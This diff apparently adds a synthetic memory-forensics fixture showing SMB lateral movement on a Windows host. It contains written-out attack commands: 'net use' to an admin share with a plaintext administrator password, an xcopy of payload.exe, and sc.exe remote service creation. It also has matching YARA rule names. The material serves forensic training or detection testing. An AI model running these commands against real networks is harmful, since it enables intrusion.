@@ -1,0 +1,215 @@
+{
+  "source_file": "lateral_movement_easy_smb.mem",
+  "metadata": {
+    "image_date": "2024-08-01 14:00:00",
+    "suggested_profile": "Win10x64_19041"
+  },
+  "processes": [
+    { "pid": 4,    "ppid": 0,   "name": "System",      "create_time": "2024-08-01 08:00:01" },
+    { "pid": 368,  "ppid": 4,   "name": "smss.exe",    "path": "C:\\Windows\\System32\\smss.exe",    "create_time": "2024-08-01 08:00:03" },
+    { "pid": 512,  "ppid": 368, "name": "csrss.exe",   "path": "C:\\Windows\\System32\\csrss.exe",   "create_time": "2024-08-01 08:00:05" },
+    { "pid": 580,  "ppid": 368, "name": "wininit.exe", "path": "C:\\Windows\\System32\\wininit.exe", "create_time": "2024-08-01 08:00:05" },
+    { "pid": 660,  "ppid": 580, "name": "services.exe","path": "C:\\Windows\\System32\\services.exe","create_time": "2024-08-01 08:00:06" },
+    { "pid": 668,  "ppid": 580, "name": "lsass.exe",   "path": "C:\\Windows\\System32\\lsass.exe",   "create_time": "2024-08-01 08:00:06" },
+    { "pid": 776,  "ppid": 660, "name": "svchost.exe", "path": "C:\\Windows\\System32\\svchost.exe", "command_line": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p",  "create_time": "2024-08-01 08:00:08" },
+    { "pid": 860,  "ppid": 660, "name": "svchost.exe", "path": "C:\\Windows\\System32\\svchost.exe", "command_line": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",     "create_time": "2024-08-01 08:00:09" },
+    { "pid": 1640, "ppid": 776, "name": "explorer.exe","path": "C:\\Windows\\explorer.exe",          "command_line": "C:\\Windows\\Explorer.EXE", "create_time": "2024-08-01 08:03:00" },
+    { "pid": 2100, "ppid": 1640,"name": "chrome.exe",  "path": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", "create_time": "2024-08-01 08:20:00" },
+    { "pid": 2400, "ppid": 1640,"name": "WINWORD.EXE", "path": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "create_time": "2024-08-01 09:00:00" },
+    {
+      "pid": 3100, "ppid": 2400, "name": "cmd.exe",
+      "path": "C:\\Windows\\System32\\cmd.exe",
+      "command_line": "cmd.exe /c net use \\\\192.168.1.200\\C$ /user:CORP\\Administrator C0rp@dm1n2024!",
+      "create_time": "2024-08-01 13:45:00"
+    },
+    {
+      "pid": 3200, "ppid": 3100, "name": "net.exe",
+      "path": "C:\\Windows\\System32\\net.exe",
+      "command_line": "net use \\\\192.168.1.200\\C$ /user:CORP\\Administrator C0rp@dm1n2024!",
+      "create_time": "2024-08-01 13:45:05"
+    },
+    {
+      "pid": 3300, "ppid": 3100, "name": "net.exe",
+      "path": "C:\\Windows\\System32\\net.exe",
+      "command_line": "net view \\\\192.168.1.200",
+      "create_time": "2024-08-01 13:45:20"
+    },
+    {
+      "pid": 3400, "ppid": 3100, "name": "xcopy.exe",
+      "path": "C:\\Windows\\System32\\xcopy.exe",
+      "command_line": "xcopy C:\\Users\\Admin\\AppData\\Local\\Temp\\payload.exe \\\\192.168.1.200\\C$\\Windows\\Temp\\ /Y",
+      "create_time": "2024-08-01 13:45:40"
+    },
+    {
+      "pid": 3500, "ppid": 3100, "name": "sc.exe",
+      "path": "C:\\Windows\\System32\\sc.exe",
+      "command_line": "sc.exe \\\\192.168.1.200 create RemoteSvc binPath= C:\\Windows\\Temp\\payload.exe start= auto",
+      "create_time": "2024-08-01 13:46:00"
+    },
+    {
+      "pid": 3600, "ppid": 3100, "name": "sc.exe",
+      "path": "C:\\Windows\\System32\\sc.exe",
+      "command_line": "sc.exe \\\\192.168.1.200 start RemoteSvc",
+      "create_time": "2024-08-01 13:46:10"
+    }
+  ],
+  "psscan_results": [
+    { "pid": 4,    "name": "System",      "offset": "0x80000000" },
+    { "pid": 660,  "name": "services.exe","offset": "0x81000000" },
+    { "pid": 1640, "name": "explorer.exe","offset": "0x82000000" },
+    { "pid": 3100, "name": "cmd.exe",     "offset": "0x83000000" },
+    { "pid": 3200, "name": "net.exe",     "offset": "0x84000000" },
+    { "pid": 3400, "name": "xcopy.exe",   "offset": "0x85000000" },
+    { "pid": 3500, "name": "sc.exe",      "offset": "0x86000000" }
+  ],
+  "network_connections": [
+    {
+      "pid": 2100, "process_name": "chrome.exe",
+      "local_address": "192.168.1.10", "local_port": 52000,
+      "remote_address": "142.250.80.46", "remote_port": 443,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 3200, "process_name": "net.exe",
+      "local_address": "192.168.1.10", "local_port": 49900,
+      "remote_address": "192.168.1.200", "remote_port": 445,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 3400, "process_name": "xcopy.exe",
+      "local_address": "192.168.1.10", "local_port": 49910,
+      "remote_address": "192.168.1.200", "remote_port": 445,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    },
+    {
+      "pid": 3500, "process_name": "sc.exe",
+      "local_address": "192.168.1.10", "local_port": 49920,
+      "remote_address": "192.168.1.200", "remote_port": 445,
+      "protocol": "TCP", "state": "ESTABLISHED"
+    }
+  ],
+  "dns_cache": [
+    { "name": "CORP-DC-01",          "record_type": 1, "data": "192.168.1.200", "ttl": 300  },
+    { "name": "www.google.com",      "record_type": 1, "data": "142.250.80.46", "ttl": 3600 },
+    { "name": "update.microsoft.com","record_type": 1, "data": "20.190.128.100","ttl": 3600 }
+  ],
+  "handles": [
+    { "pid": 3100, "type": "File",   "name": "\\\\192.168.1.200\\C$\\Windows\\Temp\\payload.exe" },
+    { "pid": 3100, "type": "Mutant", "name": "\\BaseNamedObjects\\Global\\LateralMove_A1B2C3" },
+    { "pid": 2400, "type": "File",   "name": "C:\\Users\\Admin\\Documents\\report.docx" },
+    { "pid": 1640, "type": "Key",    "name": "HKCU\\Software\\Microsoft\\Windows\\Shell\\Bags" }
+  ],
+  "vad_regions": [
+    {
+      "pid": 3100, "process_name": "cmd.exe",
+      "start": "0x00400000", "end": "0x0042FFFF",
+      "tag": "Vad", "protection": "PAGE_EXECUTE_READ",
+      "private_memory": false, "mapped_file": "C:\\Windows\\System32\\cmd.exe", "entropy": 4.80
+    },
+    {
+      "pid": 1640, "process_name": "explorer.exe",
+      "start": "0x00700000", "end": "0x008FFFFF",
+      "tag": "Vad", "protection": "PAGE_EXECUTE_READ",
+      "private_memory": false, "mapped_file": "C:\\Windows\\explorer.exe", "entropy": 5.10
+    }
+  ],
+  "suspicious_strings": [
+    { "pid": 3100, "process_name": "cmd.exe", "value": "net use \\\\192.168.1.200\\C$ /user:CORP\\Administrator C0rp@dm1n2024!" },
+    { "pid": 3100, "process_name": "cmd.exe", "value": "xcopy payload.exe \\\\192.168.1.200\\C$\\Windows\\Temp\\" },
+    { "pid": 3100, "process_name": "cmd.exe", "value": "sc.exe \\\\192.168.1.200 create RemoteSvc" },
+    { "pid": 3500, "process_name": "sc.exe",  "value": "\\\\192.168.1.200 start RemoteSvc" }
+  ],
+  "crypto_materials": [],
+  "modscan": [
+    { "name": "ntoskrnl.exe", "base": "0xFFFFF80012340000", "size": 1024000, "path": "C:\\Windows\\System32\\ntoskrnl.exe" },
+    { "name": "hal.dll",      "base": "0xFFFFF80013000000", "size": 98304,   "path": "C:\\Windows\\System32\\hal.dll" }
+  ],
+  "modules": [
+    { "name": "ntoskrnl.exe", "base": "0xFFFFF80012340000", "size": 1024000, "path": "C:\\Windows\\System32\\ntoskrnl.exe" },
+    { "name": "hal.dll",      "base": "0xFFFFF80013000000", "size": 98304,   "path": "C:\\Windows\\System32\\hal.dll" }
+  ],
+  "ssdt_entries": [
+    { "index": 1, "service": "NtOpenProcess", "address": "0xFFFFF80012345678", "module": "ntoskrnl.exe" },
+    { "index": 5, "service": "NtCreateFile",  "address": "0xFFFFF80012399000", "module": "ntoskrnl.exe" }
+  ],
+  "services": [
+    { "name": "DcomLaunch", "display_name": "DCOM Server Process Launcher", "state": "Running", "binary_path": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p", "start_type": "Auto" },
+    { "name": "LanmanWorkstation", "display_name": "Workstation", "state": "Running", "binary_path": "C:\\Windows\\System32\\svchost.exe -k NetworkService -p", "start_type": "Auto" }
+  ],
+  "registry_keys": [
+    {
+      "path": "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa",
+      "value_name": "LmCompatibilityLevel",
+      "value_data": "0x00000001"
+    },
+    {
+      "path": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RecentDocs",
+      "value_name": "report.docx", "value_data": "report.docx"
+    }
+  ],
+  "scheduled_tasks": [
+    { "task_name": "GoogleUpdateTaskMachineCore", "path": "\\", "state": "Ready", "command": "C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe /c" }
+  ],
+  "wmi_subscriptions": [],
+  "filescan": [
+    { "offset": "0x1000", "name": "\\Device\\HarddiskVolume3\\Users\\Admin\\AppData\\Local\\Temp\\payload.exe", "type": "File" },
+    { "offset": "0x2000", "name": "\\Device\\HarddiskVolume3\\Windows\\System32\\net.exe",                    "type": "File" },
+    { "offset": "0x3000", "name": "\\Device\\HarddiskVolume3\\Windows\\System32\\sc.exe",                     "type": "File" }
+  ],
+  "yarascan": [
+    { "rule": "Lateral_SMB_Net_Use_Credentials", "component": "Process:3100", "offset": "0x00401000", "data": "net use with credentials to remote host" },
+    { "rule": "Lateral_SC_Remote_Service",        "component": "Process:3500", "offset": "0x00100000", "data": "sc.exe remote service creation pattern" }
+  ],
+  "mbrscan": [{ "offset": "0x0", "signature": "Windows Boot Manager (valid)", "stage": "Stage 1" }],
+  "dlls": [
+    { "pid": 3100, "dll_name": "ntdll.dll",   "path": "C:\\Windows\\System32\\ntdll.dll"   },
+    { "pid": 3100, "dll_name": "netapi32.dll", "path": "C:\\Windows\\System32\\netapi32.dll"},
+    { "pid": 1640, "dll_name": "ntdll.dll",   "path": "C:\\Windows\\System32\\ntdll.dll"   },
+    { "pid": 1640, "dll_name": "shell32.dll",  "path": "C:\\Windows\\System32\\shell32.dll" }
+  ],
+  "mft": [
+    { "offset": "0x1000", "record": 20010, "path": "C:\\Users\\Admin\\AppData\\Local\\Temp\\payload.exe", "created": "2024-08-01 13:44:50", "link": 1 }
+  ],
+  "idt":  [{ "index": 14, "address": "0xFFFFF80004000000", "module": "ntoskrnl.exe", "section": ".text" }],
+  "gdt":  [{ "selector": "0x10", "base": "0x00000000", "limit": "0xFFFFFFFF", "type": "Code" }],
+  "shimcache": [
+    { "path": "C:\\Windows\\System32\\net.exe",   "modified": "2022-01-10 08:00:00", "size": 65536 },
+    { "path": "C:\\Windows\\System32\\xcopy.exe", "modified": "2022-01-10 08:00:00", "size": 98304 },
+    { "path": "C:\\Windows\\System32\\sc.exe",    "modified": "2022-01-10 08:00:00", "size": 73728 }
+  ],
+  "userassist": [
+    { "path": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",     "count": 25, "last_run": "2024-08-01 08:20:00" },
+    { "path": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE","count": 10, "last_run": "2024-08-01 09:00:00" }
+  ],
+  "callbacks": [{ "type": "PsSetCreateProcessNotifyRoutine", "callback": "0xFFFFF80012C10000", "module": "ntoskrnl.exe" }],
+  "drivers": [
+    { "name": "ntoskrnl.exe", "base": "0xFFFFF80012340000", "size": 1024000, "path": "C:\\Windows\\System32\\ntoskrnl.exe" },
+    { "name": "hal.dll",      "base": "0xFFFFF80013000000", "size": 98304,   "path": "C:\\Windows\\System32\\hal.dll" }
+  ],
+  "timers":  [{ "offset": "0x100", "timer": "0xFFFFF80000000001", "module": "ntoskrnl.exe", "due_time": "5000", "period": 0 }],
+  "arp_cache": [
+    { "ip_address": "192.168.1.1",   "mac_address": "C8:7F:54:AA:BB:01", "type": "Dynamic", "interface": "Ethernet0" },
+    { "ip_address": "192.168.1.10",  "mac_address": "00:0C:29:D3:E4:F5", "type": "Static",  "interface": "Ethernet0" },
+    { "ip_address": "192.168.1.200", "mac_address": "00:50:56:A1:B2:C3", "type": "Dynamic", "interface": "Ethernet0" }
+  ],
+  "environment_variables": [
+    { "key": "PATH",     "value": "C:\\Windows\\system32;C:\\Windows;C:\\Windows\\System32\\Wbem" },
+    { "key": "TEMP",     "value": "C:\\Users\\Admin\\AppData\\Local\\Temp" },
+    { "key": "USERNAME", "value": "Admin" },
+    { "key": "USERDOMAIN","value": "CORP" }
+  ],
+  "entropy_regions": [
+    { "pid": 3100, "process_name": "cmd.exe",     "base_address": "0x00400000", "entropy": 4.80, "protection": "PAGE_EXECUTE_READ" },
+    { "pid": 1640, "process_name": "explorer.exe","base_address": "0x00700000", "entropy": 4.95, "protection": "PAGE_EXECUTE_READ" }
+  ],
+  "threads": [
+    { "pid": 3100, "tid": 3101, "process_name": "cmd.exe",     "start_address": "0x00401000", "priority": 8, "state": "Running" },
+    { "pid": 1640, "tid": 1641, "process_name": "explorer.exe","start_address": "0x00701000", "priority": 6, "state": "Waiting" }
+  ],
+  "process_privileges": [
+    { "privilege": "SeNetworkLogonRight",     "description": "Access this computer from network", "state": "Enabled"  },
+    { "privilege": "SeDebugPrivilege",        "description": "Debug programs",                    "state": "Enabled"  },
+    { "privilege": "SeShutdownPrivilege",     "description": "Shut down the system",              "state": "Disabled" },
+    { "privilege": "SeChangeNotifyPrivilege", "description": "Bypass traverse checking",          "state": "Enabled"  }
+  ]
+}
